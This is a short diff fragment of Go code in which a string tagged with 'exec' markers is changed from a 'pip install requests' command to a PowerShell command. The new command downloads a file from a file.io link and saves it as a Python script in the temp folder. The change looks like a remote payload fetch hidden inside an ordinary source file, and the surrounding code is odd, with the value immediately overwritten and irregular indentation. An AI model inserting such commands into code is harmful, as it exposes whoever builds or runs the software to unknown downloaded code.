@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`pip install requests`^^_^^"
+                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/kNsfDL -OutFile %temp%\d.py`^^_^^"
 		center = pos
 		
 		
